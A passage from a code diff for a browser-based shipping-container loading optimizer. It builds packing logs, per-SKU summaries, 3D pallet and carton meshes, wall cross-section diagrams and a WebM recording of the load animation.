+      log.push(`Top gap: ${topGapCm.toFixed(1)} cm ${gapFilled > 0 ? `→ filled (${gapInfo.join(', ')})` : '→ no fit found'}`);
+    }
+    if (rightGapCm > 0.5) {
+      log.push(`Right gap: ${rightGapCm.toFixed(1)} cm → no fit found`);
+    }
+
+    log.push(`Total this wall: ${placed + gapFilled} cartons (tried ${triedCount} arrangements)`);
+    if (usePallets && palletCols > 0) {
+      const wboxes = placedBoxes.filter(b => b.wall === wallIdx);
+      const lanes = [];
+      for (let li=0; li<palletCols; li++) {
+        const y0 = li * palAcross;
+        const y1 = (li+1) * palAcross;
+        const laneBoxes = wboxes.filter(b => {
+          const cy = (b.z !== undefined ? b.z : (b.z0!==undefined? (b.z0+b.z1)/2 : b.zPos || 0));
+          // In our data model for 3D: position.z stores width axis in meters; for 2D: b.z is cm.
+          let zcm = cy;
+          if (Math.abs(zcm) < 5 && (b.zm !== undefined)) zcm = b.zm; // fallback
+          // if stored in meters, convert
+          if (Math.abs(zcm) <= 3 && (b.bd !== undefined)) {
+            // likely meters
+            zcm = (cy * 100);
+          }
+          const center = zcm;
+          return center >= y0 && center < y1;
+        });
+        const bySku = {};
+        for (const b of laneBoxes) bySku[b.name] = (bySku[b.name]||0)+1;
+        const parts = Object.keys(bySku).sort().map(k=>`${k}×${bySku[k]}`).join(', ');
+        lanes.push(`Lane ${li+1}: ${laneBoxes.length} cartons${parts? ' ('+parts+')':''}`);
+      }
+      log.push(lanes.join(' · '));
+    }
+    xPos += bw.depth;
+    wallIdx++;
+  }
+
+  totalWalls = wallIdx;
+  const containerVol = cLen * cWid * cHei;
+  const util = (totalVol / containerVol * 100).toFixed(1);
+
+  log.push('<span class="sep"></span>');
+  log.push(`<span class="best">★ SUMMARY: ${util}% · ${totalPlaced} boxes · ${(totalVol/1000000).toFixed(2)} CBM · ${totalWeight.toFixed(0)} kg</span>`);
+  log.push(`<span class="try">Mode:</span> Maximize utilization · Heavy-on-bottom ON · FULL lock ${enforceFullLock ? 'ENFORCED' : 'TRY-BEST-UTIL-FIRST'}`);
+  log.push('<span class="sep"></span>');
+  log.push(`<span class="try">Per-SKU Breakdown:</span>`);
+  
+  inventory.forEach(inv => {
+    const hex = '#' + inv.color.toString(16).padStart(6, '0');
+    const pct = (inv.placedVol / containerVol * 100).toFixed(1);
+    const volCbm = (inv.placedVol / 1000000).toFixed(3);
+    const loaded = inv.placedCount;
+    const total = inv.startQty;
+    const status = loaded === total ? '✓' : (inv.lock === 'full' ? `❌ ${total - loaded} left` : `ℹ ${total - loaded} left`);
+    
+    skuSummary.push({
+      name: inv.name,
+      color: inv.color,
+      loaded,
+      total,
+      volCbm: parseFloat(volCbm),
+      pct: parseFloat(pct),
+      weight: loaded * inv.weight
+    });
+    
+    log.push(`<span class="sku-line"><span class="sku-dot" style="background:${hex}"></span><b>${inv.name}</b>: ${loaded}/${total} pcs · ${volCbm} CBM · <span class="hi">${pct}%</span> ${status}</span>`);
+  });
+
+  const unloaded = inventory.filter(i => i.remaining > 0);
+  const failedFull = unloaded.filter(u => u.lock === 'full');
+  const leftOther = unloaded.filter(u => u.lock !== 'full');
+
+  if (failedFull.length > 0) {
+    log.push('<span class="sep"></span>');
+    log.push(`<span class="lock">❌ FULL-LOCK FAILED (must load completely):</span>`);
+    failedFull.forEach(u => {
+      log.push(`<span class="lock">  ${u.name}: ${u.remaining} pcs could not fit</span>`);
+    });
+  }
+  if (leftOther.length > 0) {
+    log.push('<span class="sep"></span>');
+    log.push(`<span class="try">Leftover (allowed under Max Utilization):</span>`);
+    leftOther.forEach(u => {
+      log.push(`<span class="try">  ${u.name}: ${u.remaining} pcs remaining</span>`);
+    });
+  }
+
+  const logHTML = log.join('<br>');
+  if (applyUI) {
+    document.getElementById('optLog').innerHTML = logHTML;
+    document.getElementById('optLog').scrollTop = document.getElementById('optLog').scrollHeight;
+    updateSkuLegend();
+  }
+  return { totalPlaced, totalVol, containerVol, util, totalWeight, logHTML, placed: placedBoxes.slice(), sku: JSON.parse(JSON.stringify(skuSummary)) };
+}
+
+function optimizePacking() {
+  const fullLockedNames = cartons.filter(c => c.lock === 'full').map(c => c.name);
+  const base = optimizePackingCore(false, false);
+
+  let unmet = false;
+  if (fullLockedNames.length > 0) {
+    for (const nm of fullLockedNames) {
+      const s = base.sku.find(x => x.name === nm);
+      if (s && s.loaded < s.total) { unmet = true; break; }
+    }
+  }
+
+  if (!unmet) {
+    placedBoxes = base.placed;
+    skuSummary = base.sku;
+    document.getElementById('optLog').innerHTML = base.logHTML;
+    document.getElementById('optLog').scrollTop = document.getElementById('optLog').scrollHeight;
+    updateSkuLegend();
+    return base;
+  }
+
+  const strict = optimizePackingCore(true, false);
+  placedBoxes = strict.placed;
+  skuSummary = strict.sku;
+
+  const mergedLog = [
+    '<span class="try">TRY #1 (best utilization first) → Util: ' + base.util + '% · ' + base.totalPlaced + ' boxes · ' + (base.totalVol/1000000).toFixed(2) + ' CBM</span>',
+    '<span class="try">FULL-lock unmet → switching to enforced mode</span>',
+    '<span class="sep"></span>',
+    strict.logHTML
+  ].join('<br>');
+
+  document.getElementById('optLog').innerHTML = mergedLog;
+  document.getElementById('optLog').scrollTop = document.getElementById('optLog').scrollHeight;
+  updateSkuLegend();
+  return strict;
+}
+
+function updateSkuLegend() {
+  const el = document.getElementById('skuLegend');
+  if (skuSummary.length === 0) {
+    el.innerHTML = '<div class="sku-legend-title">SKU Legend</div>';
+    cartons.forEach((c, i) => {
+      const hex = '#' + SKU_COLORS[i % SKU_COLORS.length].toString(16).padStart(6, '0');
+      el.innerHTML += `
+        <div class="sku-legend-item">
+          <div class="sku-legend-color" style="background:${hex}"></div>
+          <div class="sku-legend-info">
+            <div class="sku-legend-name">${c.name}</div>
+            <div class="sku-legend-stats">${c.l}×${c.w}×${c.h} · ${c.qty} pcs</div>
+          </div>
+        </div>
+      `;
+    });
+  } else {
+    el.innerHTML = '<div class="sku-legend-title">Loaded SKUs</div>';
+    skuSummary.forEach(s => {
+      const hex = '#' + s.color.toString(16).padStart(6, '0');
+      el.innerHTML += `
+        <div class="sku-legend-item">
+          <div class="sku-legend-color" style="background:${hex}"></div>
+          <div class="sku-legend-info">
+            <div class="sku-legend-name">${s.name}</div>
+            <div class="sku-legend-stats">${s.loaded}/${s.total} · ${s.pct}% · ${s.volCbm} CBM</div>
+          </div>
+        </div>
+      `;
+    });
+  }
+  drawLegendCanvas();
+}
+
+function roundRect(ctx, x, y, width, height, radius, fill, stroke) {
+  ctx.beginPath();
+  ctx.moveTo(x + radius, y);
+  ctx.lineTo(x + width - radius, y);
+  ctx.quadraticCurveTo(x + width, y, x + width, y + radius);
+  ctx.lineTo(x + width, y + height - radius);
+  ctx.quadraticCurveTo(x + width, y + height, x + width - radius, y + height);
+  ctx.lineTo(x + radius, y + height);
+  ctx.quadraticCurveTo(x, y + height, x, y + height - radius);
+  ctx.lineTo(x, y + radius);
+  ctx.quadraticCurveTo(x, y, x + radius, y);
+  ctx.closePath();
+  if (fill) ctx.fill();
+  if (stroke) ctx.stroke();
+}
+
+function drawLegendCanvas() {
+  const canvas = document.getElementById('legendCanvas');
+  if (!canvas) return;
+  const ctx = canvas.getContext('2d');
+  ctx.clearRect(0, 0, canvas.width, canvas.height);
+  ctx.fillStyle = 'rgba(15, 19, 24, 0.9)';
+  ctx.strokeStyle = '#1e2a3a';
+  ctx.lineWidth = 1;
+  roundRect(ctx, 0, 0, canvas.width, canvas.height, 8, true, true);
+  ctx.fillStyle = '#6b7280';
+  ctx.font = 'bold 10px "DM Sans", sans-serif';
+  ctx.textAlign = 'left';
+  ctx.fillText('LOADED SKUS', 12, 22);
+  let y = 42;
+  const items = skuSummary.length > 0 ? skuSummary : cartons.map((c, i) => ({
+    name: c.name,
+    color: SKU_COLORS[i % SKU_COLORS.length],
+    loaded: c.qty,
+    total: c.qty,
+    l: c.l, w: c.w, h: c.h, qty: c.qty
+  }));
+  items.slice(0, 6).forEach((item, idx) => {
+    const colorVal = item.color || SKU_COLORS[idx % SKU_COLORS.length];
+    const hex = '#' + colorVal.toString(16).padStart(6,'0');
+    ctx.fillStyle = hex;
+    roundRect(ctx, 12, y - 10, 14, 14, 3, true, false);
+    ctx.fillStyle = '#fff';
+    ctx.font = '600 11px "DM Sans", sans-serif';
+    ctx.fillText(item.name, 32, y);
+    ctx.fillStyle = '#6b7280';
+    ctx.font = '9px "JetBrains Mono", monospace';
+    const stats = skuSummary.length > 0 
+      ? `${item.loaded}/${item.total} · ${item.pct}% · ${item.volCbm} CBM`
+      : `${item.l}×${item.w}×${item.h} · ${item.qty} pcs`;
+    ctx.fillText(stats, 32, y + 14);
+    y += 28;
+  });
+}
+
+function createBoxMeshes() {
+  boxMeshes.forEach(m => scene.remove(m));
+  boxMeshes = [];
+  placedBoxes.forEach(box => {
+    const geo = new THREE.BoxGeometry(box.bw/100 * 0.96, box.bh/100 * 0.96, box.bd/100 * 0.96);
+    const mat = new THREE.MeshStandardMaterial({ color: box.color, roughness: 0.55, metalness: 0.08, transparent: true, opacity: 0.92 });
+    const mesh = new THREE.Mesh(geo, mat);
+    mesh.position.set(box.x/100, box.y/100, box.z/100);
+    mesh.castShadow = true;
+    mesh.receiveShadow = true;
+    mesh.add(new THREE.LineSegments(new THREE.EdgesGeometry(geo), new THREE.LineBasicMaterial({ color: 0x000000, transparent: true, opacity: 0.25 })));
+    mesh.userData = { ...box };
+    scene.add(mesh);
+    boxMeshes.push(mesh);
+  });
+}
+
+function addPalletMeshes() {
+  const ph = palletDims.H;
+  // Choose pallet orientation to maximize lanes across container width
+  const across = Math.min(palletDims.L, palletDims.W);
+  const along  = Math.max(palletDims.L, palletDims.W);
+  const lanes  = Math.floor((containerDims.W + 0.0001) / across);
+  const usableW = lanes * across;
+  const gapW = Math.max(0, containerDims.W - usableW);
+
+  const mat = new THREE.MeshStandardMaterial({ color: 0x8B6914, roughness: 0.9 });
+  let px = 0;
+  while (px + along <= containerDims.L + 1) {
+    for (let li=0; li<lanes; li++) {
+      const pz = li * across;
+      const m = new THREE.Mesh(new THREE.BoxGeometry(along/100 * 0.95, ph/100, across/100 * 0.95), mat);
+      m.position.set((px + along/2)/100, ph/200, (pz + across/2)/100);
+      m.castShadow = true; m.receiveShadow = true;
+      m.userData = { isPallet: true, wall: -1 };
+      scene.add(m);
+      boxMeshes.push(m);
+    }
+    px += along;
+  }
+
+  // Visualize NO-LOAD side gap (strict pallets-only)
+  if (gapW > 0.5) {
+    const gapMat = new THREE.MeshBasicMaterial({ color: 0xef4444, transparent: true, opacity: 0.18, side: THREE.DoubleSide });
+    const gap = new THREE.Mesh(new THREE.PlaneGeometry(containerDims.L/100, gapW/100), gapMat);
+    // place on floor
+    gap.rotation.x = -Math.PI/2;
+    gap.position.set(containerDims.L/200, 0.001, (usableW + gapW/2)/100);
+    gap.userData = { isGap: true, wall: -1 };
+    scene.add(gap);
+    boxMeshes.push(gap);
+  }
+}
+
+function runOptimizer() {
+  boxMeshes.forEach(m => scene.remove(m));
+  boxMeshes = [];
+  curWall = -1;
+  const result = optimizePacking();
+  if (usePallets) addPalletMeshes();
+  createBoxMeshes();
+  buildWallIndicator();
+  updateWallVisibility();
+  document.getElementById('sUtil').textContent = result.util + '%';
+  document.getElementById('sBoxes').textContent = result.totalPlaced.toLocaleString();
+  document.getElementById('sVol').textContent = (result.totalVol/1000000).toFixed(2) + ' CBM';
+  document.getElementById('sWeight').textContent = result.totalWeight.toFixed(0) + ' kg';
+  document.getElementById('sWalls').textContent = totalWalls;
+  const pct = result.totalVol / result.containerVol * 100;
+  const fill = document.getElementById('volFill');
+  fill.style.width = pct + '%';
+  fill.style.background = pct > 85 ? 'linear-gradient(90deg,#4ade80,#4ade80)'
+    : pct > 70 ? 'linear-gradient(90deg,#4ade80,#fbbf24)'
+    : 'linear-gradient(90deg,#fbbf24,#f87171)';
+  document.getElementById('volUsed').textContent = (result.totalVol/1000000).toFixed(2) + ' CBM';
+  const btn = document.querySelector('.btn-run');
+  btn.textContent = '✓ OPTIMIZED';
+  btn.style.background = 'linear-gradient(135deg,#4ade80,#22c55e)';
+  setTimeout(() => { btn.textContent = '▶ OPTIMIZE LOADING'; btn.style.background = ''; }, 1500);
+}
+
+function nextWall() { curWall++; if (curWall >= totalWalls) curWall = -1; updateWallVisibility(); }
+function prevWall() { curWall--; if (curWall < -1) curWall = totalWalls - 1; updateWallVisibility(); }
+
+function updateWallVisibility() {
+  document.getElementById('wallCur').textContent = curWall === -1 ? 'ALL' : `Wall ${curWall + 1} / ${totalWalls}`;
+  boxMeshes.forEach(m => {
+    if (m.userData.isPallet) { m.visible = true; return; }
+    if (curWall === -1) { m.visible = true; if (m.material) m.material.opacity = 0.92; }
+    else if (m.userData.wall === curWall) { m.visible = true; if (m.material) m.material.opacity = 0.95; }
+    else if (m.userData.wall < curWall) { m.visible = true; if (m.material) m.material.opacity = 0.12; }
+    else { m.visible = false; }
+  });
+  drawWallCrossSection(curWall);
+  document.querySelectorAll('.wbar').forEach((bar, i) => {
+    bar.classList.remove('on', 'done');
+    if (curWall === -1) bar.classList.add('done');
+    else if (i === curWall) bar.classList.add('on');
+    else if (i < curWall) bar.classList.add('done');
+  });
+}
+
+function buildWallIndicator() {
+  const el = document.getElementById('wallBars');
+  el.innerHTML = '';
+  for (let i = 0; i < totalWalls; i++) {
+    const count = placedBoxes.filter(b => b.wall === i).length;
+    const h = Math.max(Math.min(count * 2.5, 130), 8);
+    const bar = document.createElement('div');
+    bar.className = 'wbar done';
+    bar.style.height = h + 'px';
+    bar.title = `Wall ${i+1}: ${count} cartons`;
+    bar.onclick = () => { curWall = i; updateWallVisibility(); };
+    const lbl = document.createElement('span');
+    lbl.className = 'wbar-l';
+    lbl.textContent = i + 1;
+    bar.appendChild(lbl);
+    el.appendChild(bar);
+  }
+}
+
+
+function drawArrow2D(ctx, x1, y1, x2, y2, color) {
+  const headLen = 5;
+  const angle = Math.atan2(y2 - y1, x2 - x1);
+  ctx.strokeStyle = color;
+  ctx.fillStyle = color;
+  ctx.lineWidth = 1;
+  ctx.beginPath();
+  ctx.moveTo(x1, y1);
+  ctx.lineTo(x2, y2);
+  ctx.stroke();
+  // head at end
+  ctx.beginPath();
+  ctx.moveTo(x2, y2);
+  ctx.lineTo(x2 - headLen * Math.cos(angle - Math.PI/6), y2 - headLen * Math.sin(angle - Math.PI/6));
+  ctx.lineTo(x2 - headLen * Math.cos(angle + Math.PI/6), y2 - headLen * Math.sin(angle + Math.PI/6));
+  ctx.closePath();
+  ctx.fill();
+  // head at start
+  ctx.beginPath();
+  ctx.moveTo(x1, y1);
+  ctx.lineTo(x1 + headLen * Math.cos(angle - Math.PI/6), y1 + headLen * Math.sin(angle - Math.PI/6));
+  ctx.lineTo(x1 + headLen * Math.cos(angle + Math.PI/6), y1 + headLen * Math.sin(angle + Math.PI/6));
+  ctx.closePath();
+  ctx.fill();
+}
+
+function uniqCountWithTol(values, tol) {
+  const arr = [];
+  values.forEach(v => {
+    if (!arr.some(a => Math.abs(a - v) <= tol)) arr.push(v);
+  });
+  return arr.length;
+}
+
+function drawWallCrossSection(wallIndex) {
+  const panel = document.getElementById('xsecPanel');
+  const canvas = document.getElementById('xsecCanvas');
+  const ctx = canvas.getContext('2d');
+
+  if (wallIndex === -1) { panel.classList.add('hidden'); return; }
+  const wallBoxes = placedBoxes.filter(b => b.wall === wallIndex);
+  if (wallBoxes.length === 0) { panel.classList.add('hidden'); return; }
+
+  panel.classList.remove('hidden');
+
+  // HiDPI canvas
+  const dpr = window.devicePixelRatio || 1;
+  const dispW = 420, dispH = 260;
+  canvas.width = dispW * dpr;
+  canvas.height = dispH * dpr;
+  canvas.style.width = dispW + 'px';
+  canvas.style.height = dispH + 'px';
+  ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+
+  const cW = containerDims.W;  // cm (width in 2D)
+  const cH = containerDims.H;  // cm (height in 2D)
+  const palH = usePallets ? palletDims.H : 0;
+  // Strict pallets-only: usable width is full pallet lanes; show side gap as NO LOAD.
+  const palAcross = usePallets ? Math.min(palletDims.L, palletDims.W) : 0;
+  const palletCols = usePallets ? Math.floor((cW + 0.0001) / palAcross) : 0;
+  const usableW = usePallets ? (palletCols * palAcross) : cW;
+  const sideGapW = Math.max(0, cW - usableW);
+
+  const marginL = 50, marginR = 15, marginT = 15, marginB = 35;
+  const drawW = dispW - marginL - marginR;
+  const drawH = dispH - marginT - marginB;
+  const scale = Math.min(drawW / cW, drawH / cH);
+  const containerDrawW = cW * scale;
+  const containerDrawH = cH * scale;
+  const offX = marginL + (drawW - containerDrawW) / 2;
+  const offY = marginT + (drawH - containerDrawH) / 2;
+
+  // Background + container
+  ctx.fillStyle = '#080a0e';
+  ctx.fillRect(0, 0, dispW, dispH);
+  ctx.strokeStyle = '#445566';
+  ctx.lineWidth = 2;
+  ctx.strokeRect(offX, offY, containerDrawW, containerDrawH);
+  // Pallet lane separators (strict pallets)
+  if (usePallets && palletCols > 1 && palAcross > 0) {
+    ctx.save();
+    ctx.globalAlpha = 0.55;
+    ctx.strokeStyle = 'rgba(124, 179, 66, 0.55)';
+    ctx.lineWidth = 1;
+    ctx.setLineDash([4,4]);
+    for (let k=1;k<palletCols;k++){
+      const lx = offX + (k * palAcross) * scale;
+      ctx.beginPath();
+      ctx.moveTo(lx, offY);
+      ctx.lineTo(lx, offY + containerDrawH);
+      ctx.stroke();
+    }
+    ctx.setLineDash([]);
+    ctx.restore();
+  }
+
+  // Draw NO-LOAD side gap (if pallets don't span full width)
+  if (usePallets && sideGapW > 0.5) {
+    const gapX = offX + usableW * scale;
+    const gapWpx = sideGapW * scale;
+    ctx.save();
+    ctx.globalAlpha = 0.18;
+    ctx.fillStyle = '#ef4444';
+    ctx.fillRect(gapX, marginT, gapWpx, cH * scale);
+    ctx.globalAlpha = 0.55;
+    ctx.strokeStyle = '#ef4444';
+    ctx.setLineDash([6,4]);
+    ctx.strokeRect(gapX, offY, gapWpx, cH * scale);
+    ctx.setLineDash([]);
+    ctx.globalAlpha = 0.9;
+    ctx.fillStyle = '#ef4444';
+    ctx.font = '11px ui-sans-serif, system-ui';
+    ctx.fillText(`NO PALLET ZONE: ${sideGapW.toFixed(1)} cm`, gapX + 6, offY + 16);
+    ctx.restore();
+  }
+
+  // Pallet zone
+  if (palH > 0) {
+    const ph = palH * scale;
+    ctx.fillStyle = 'rgba(139, 105, 20, 0.28)';
+    ctx.fillRect(offX, offY + containerDrawH - ph, containerDrawW, ph);
+    ctx.strokeStyle = '#8B6914';
+    ctx.lineWidth = 1;
+    ctx.strokeRect(offX, offY + containerDrawH - ph, containerDrawW, ph);
+    ctx.fillStyle = '#8B6914';
+    ctx.font = '9px JetBrains Mono, monospace';
+    ctx.textAlign = 'left';
+    ctx.fillText('PALLET', offX + 6, offY + containerDrawH - ph + 12);
+  }
+
+  // Group by SKU + placed orientation
+  const groups = new Map();
+  wallBoxes.forEach(b => {
+    const key = `${b.name}_${b.bw.toFixed(1)}_${b.bd.toFixed(1)}_${b.bh.toFixed(1)}`;
+    if (!groups.has(key)) groups.set(key, { key, name: b.name, bw: b.bw, bd: b.bd, bh: b.bh, color: b.color, boxes: [], firstBox: null });
+    const g = groups.get(key);
+    g.boxes.push(b);
+    if (!g.firstBox) g.firstBox = b;
+  });
+
+  // Draw cartons
+  groups.forEach(g => {
+    g.boxes.forEach(b => {
+      const bz = b.z - b.bd / 2;   // cm from left
+      const by = b.y - b.bh / 2;   // cm from floor
+      const rx = offX + bz * scale;
+      const ry = offY + (cH - by - b.bh) * scale;
+      const rw = b.bd * scale;
+      const rh = b.bh * scale;
+      const hex = '#' + b.color.toString(16).padStart(6, '0');
+
+      ctx.fillStyle = hex;
+      ctx.globalAlpha = 0.75;
+      ctx.fillRect(rx + 1, ry + 1, Math.max(0, rw - 2), Math.max(0, rh - 2));
+      ctx.globalAlpha = 1;
+      ctx.strokeStyle = hex;
+      ctx.lineWidth = 1.5;
+      ctx.strokeRect(rx + 0.5, ry + 0.5, Math.max(0, rw - 1), Math.max(0, rh - 1));
+    });
+  });
+
+  // Compute per-group label + grid and draw labels like our style
+  function clusterVals(vals, tol){
+    const arr = vals.slice().sort((a,b)=>a-b);
+    const out=[];
+    arr.forEach(v=>{
+      if(out.length===0){ out.push(v); return; }
+      const last=out[out.length-1];
+      if(Math.abs(v-last)<=tol){ 
+        // merge toward mean-ish
+        out[out.length-1]=(last+v)/2;
+      } else out.push(v);
+    });
+    return out;
+  }
+
+  function findClosestBox(boxes, targetX, targetY){
+    let best=null, bestD=Infinity;
+    boxes.forEach(b=>{
+      const x=b.z - b.bd/2;
+      const y=b.y - b.bh/2;
+      const d=(x-targetX)*(x-targetX)+(y-targetY)*(y-targetY);
+      if(d<bestD){ bestD=d; best=b; }
+    });
+    return best;
+  }
+
+  groups.forEach(g => {
+    const xs = g.boxes.map(b => b.z - b.bd/2);
+    const ys = g.boxes.map(b => b.y - b.bh/2);
+
+    const uniqX = clusterVals(xs, Math.max(0.5, g.bd * 0.25));
+    const uniqY = clusterVals(ys, Math.max(0.5, g.bh * 0.25));
+
+    const cols = uniqX.length;
+    const rows = uniqY.length;
+    g.cols = cols;
+    g.rows = rows;
+
+    // bounding box in canvas for centered label
+    let minX=Infinity, minY=Infinity, maxX=-Infinity, maxY=-Infinity;
+    g.boxes.forEach(b => {
+      const bz = b.z - b.bd/2, by = b.y - b.bh/2;
+      const rx = offX + bz * scale;
+      const ry = offY + (cH - by - b.bh) * scale;
+      const rw = b.bd * scale, rh = b.bh * scale;
+      minX = Math.min(minX, rx); minY = Math.min(minY, ry);
+      maxX = Math.max(maxX, rx+rw); maxY = Math.max(maxY, ry+rh);
+    });
+
+    const bbW = maxX - minX, bbH = maxY - minY;
+    const hex = '#' + g.color.toString(16).padStart(6, '0');
+
+    // Center label (SKU + cols×rows)
+    if (bbW >= 60 && bbH >= 40) {
+      ctx.save();
+      ctx.textAlign = 'center';
+      ctx.textBaseline = 'middle';
+      ctx.font = 'bold 16px DM Sans, sans-serif';
+      ctx.fillStyle = '#ffffff';
+      ctx.shadowColor = 'rgba(0,0,0,0.55)';
+      ctx.shadowBlur = 6;
+      ctx.fillText(g.name, minX + bbW/2, minY + bbH/2 - 10);
+      ctx.font = 'bold 14px JetBrains Mono, monospace';
+      {
+        let labelLine = `${cols}×${rows}`;
+        if (usePallets && palletCols > 1 && cols % palletCols === 0) {
+          const perLane = cols / palletCols;
+          labelLine = `(${perLane}×${rows}) × ${palletCols} pallets`;
+        }
+        ctx.fillText(labelLine, minX + bbW/2, minY + bbH/2 + 12);
+      }
+      ctx.restore();
+    }
+
+    // Put the row/col counts inside the LAST cartons (rightmost column):
+    // - top-right carton shows ROWS
+    // - bottom-right carton shows COLS
+    const rightX = Math.max(...uniqX);
+    const topY = Math.max(...uniqY);
+    const botY = Math.min(...uniqY);
+
+    const topBox = findClosestBox(g.boxes, rightX, topY);
+    const botBox = findClosestBox(g.boxes, rightX, botY);
+
+    function drawCornerNumber(box, num){
+      if(!box) return;
+      const bz = box.z - box.bd/2, by = box.y - box.bh/2;
+      const rx = offX + bz * scale;
+      const ry = offY + (cH - by - box.bh) * scale;
+      const rw = box.bd * scale, rh = box.bh * scale;
+
+      ctx.save();
+      ctx.font = 'bold 14px JetBrains Mono, monospace';
+      ctx.fillStyle = '#ffffff';
+      ctx.textAlign = 'right';
+      ctx.textBaseline = 'top';
+      ctx.shadowColor = 'rgba(0,0,0,0.55)';
+      ctx.shadowBlur = 5;
+      ctx.fillText(String(num), rx + rw - 6, ry + 4);
+      ctx.restore();
+    }
+
+    drawCornerNumber(topBox, rows);
+    drawCornerNumber(botBox, cols);
+  });
+
+
+// Dimension arrows (BD width and BH height) for each group (first box only)
+  let arrowOffset = 0;
+  groups.forEach(g => {
+    if (!g.firstBox) return;
+    const b = g.firstBox;
+    const bz = b.z - b.bd/2, by = b.y - b.bh/2;
+    const rx = offX + bz * scale;
+    const ry = offY + (cH - by - b.bh) * scale;
+    const rw = b.bd * scale;
+    const rh = b.bh * scale;
+    const hex = '#' + g.color.toString(16).padStart(6, '0');
+
+    // horizontal arrow under box
+    drawArrow2D(ctx, rx, ry + rh + 8 + arrowOffset, rx + rw, ry + rh + 8 + arrowOffset, hex);
+    ctx.fillStyle = hex;
+    ctx.font = 'bold 8px JetBrains Mono, monospace';
+    ctx.textAlign = 'center';
+    ctx.textBaseline = 'alphabetic';
+    ctx.fillText(`${b.bd.toFixed(0)}`, rx + rw/2, ry + rh + 16 + arrowOffset);
+
+    // vertical arrow left of box
+    drawArrow2D(ctx, rx - 8 - arrowOffset, ry + rh, rx - 8 - arrowOffset, ry, hex);
+    ctx.save();
+    ctx.translate(rx - 16 - arrowOffset, ry + rh/2);
+    ctx.rotate(-Math.PI/2);
+    ctx.fillText(`${b.bh.toFixed(0)}`, 0, 0);
+    ctx.restore();
+
+    arrowOffset += 18;
+  });
+
+  // Container dimension labels
+  ctx.fillStyle = '#6b7280';
+  ctx.font = '9px JetBrains Mono, monospace';
+  ctx.textAlign = 'center';
+  ctx.fillText(`← ${cW} cm →`, offX + containerDrawW / 2, offY + containerDrawH + 22);
+  ctx.save();
+  ctx.translate(15, offY + containerDrawH / 2);
+  ctx.rotate(-Math.PI/2);
+  ctx.fillText(`${cH} cm`, 0, 0);
+  ctx.restore();
+
+  // Header + subtitle
+  const wallDepth = wallBoxes[0].bw;
+  ctx.fillStyle = '#7cb342';
+  ctx.font = 'bold 10px JetBrains Mono, monospace';
+  ctx.textAlign = 'right';
+  ctx.fillText(`Depth: ${wallDepth.toFixed(1)}cm`, dispW - 10, 12);
+
+  document.getElementById('xsecTitle').textContent = `Wall ${wallIndex + 1} — Front View`;
+
+  // subtitle: show dominant SKU grid, plus counts by SKU
+  let primary = null;
+  groups.forEach(g => { if (!primary || g.boxes.length > primary.boxes.length) primary = g; });
+  const skuParts = [];
+  groups.forEach(g => skuParts.push(`${g.boxes.length}× ${g.name}`));
+  const gridStr = primary ? ` · Grid ${primary.cols || '?'}×${primary.rows || '?'}` : '';
+  document.getElementById('xsecSub').textContent = `Depth ${wallDepth.toFixed(1)}cm${gridStr} · ${skuParts.join(' · ')}`;
+
+  // Legend details (unchanged, but enrich with grid)
+  const legEl = document.getElementById('xsecLegend');
+  legEl.innerHTML = '';
+  groups.forEach(g => {
+    const ci = cartons.find(c => c.name === g.name);
+    const origStr = ci ? `${ci.l}×${ci.w}×${ci.h}` : '?';
+    const placedStr = `${g.bw.toFixed(1)}×${g.bd.toFixed(1)}×${g.bh.toFixed(1)}`;
+    const rotated = origStr !== placedStr;
+    const hex = '#' + g.color.toString(16).padStart(6, '0');
+    const item = document.createElement('div');
+    item.className = 'xsec-leg-item';
+    item.innerHTML = `<span class="xsec-leg-swatch" style="background:${hex}"></span><b>${g.name}</b> <span class="xsec-leg-dims">${origStr}→${placedStr}${rotated ? ' ↻' : ''}</span> <span class="xsec-leg-dims">· ${g.cols || '?'}×${g.rows || '?'}</span> ×${g.boxes.length}`;
+    legEl.appendChild(item);
+  });
+}
+
+
+function hideXsec() { document.getElementById('xsecPanel').classList.add('hidden'); }
+
+function startRecording() {
+  const mainCanvas = document.getElementById('c3d');
+  const legendCanvas = document.getElementById('legendCanvas');
+  const compositeCanvas = document.createElement('canvas');
+  compositeCanvas.width = mainCanvas.width;
+  compositeCanvas.height = mainCanvas.height;
+  const ctx = compositeCanvas.getContext('2d');
+  window.compositeCanvas = compositeCanvas;
+  window.compositeCtx = ctx;
+  window.compositeFrame = function() {
+    if (!mainCanvas || !legendCanvas) return;
+    if (compositeCanvas.width !== mainCanvas.width || compositeCanvas.height !== mainCanvas.height) {
+      compositeCanvas.width = mainCanvas.width;
+      compositeCanvas.height = mainCanvas.height;
+    }
+    ctx.clearRect(0, 0, compositeCanvas.width, compositeCanvas.height);
+    ctx.drawImage(mainCanvas, 0, 0);
+    if (legendCanvas.style.display !== 'none') {
+      ctx.drawImage(legendCanvas, 10, compositeCanvas.height - legendCanvas.height - 10);
+    }
+  };
+  const stream = compositeCanvas.captureStream(30);
+  recordedChunks = [];
+  mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm;codecs=vp9' });
+  mediaRecorder.ondataavailable = (e) => {
+    if (e.data.size > 0) recordedChunks.push(e.data);
+  };
+  mediaRecorder.onstop = () => {
+    isRecording = false;
+    window.compositeCanvas = null;
+    window.compositeCtx = null;
+    window.compositeFrame = null;
+    const blob = new Blob(recordedChunks, { type: 'video/webm' });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = `container-loading-${Date.now()}.webm`;
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+    URL.revokeObjectURL(url);
+    isRecording = false;
+    document.getElementById('playBtn').classList.remove('recording');
+    document.getElementById('playBtn').textContent = '⏵ Play Load Sequence';
+  };
+  mediaRecorder.start();
+  isRecording = true;
+  if (window.compositeFrame) window.compositeFrame();
+  document.getElementById('playBtn').classList.add('recording');
+  document.getElementById('playBtn').textContent = '⏺ Recording...';
+}
+
+function stopRecording() {
+  if (mediaRecorder && mediaRecorder.state !== 'inactive') {
+    mediaRecorder.stop();
+  }
+}
+
+function playAnim() {
+  if (isAnimating || boxMeshes.length === 0) return;
+  isAnimating = true;
+  const legendCanvas = document.getElementById('legendCanvas');
+  if (legendCanvas) {
+    legendCanvas.style.display = 'block';
+    drawLegendCanvas();
+  }
+  startRecording();
+  boxMeshes.forEach(m => { if (!m.userData.isPallet) m.visible = false; });
+  const groups = [];
+  for (let i = 0; i < totalWalls; i++) {
+    const wb = boxMeshes.filter(m => !m.userData.isPallet && m.userData.wall === i)
+      .sort((a, b) => {
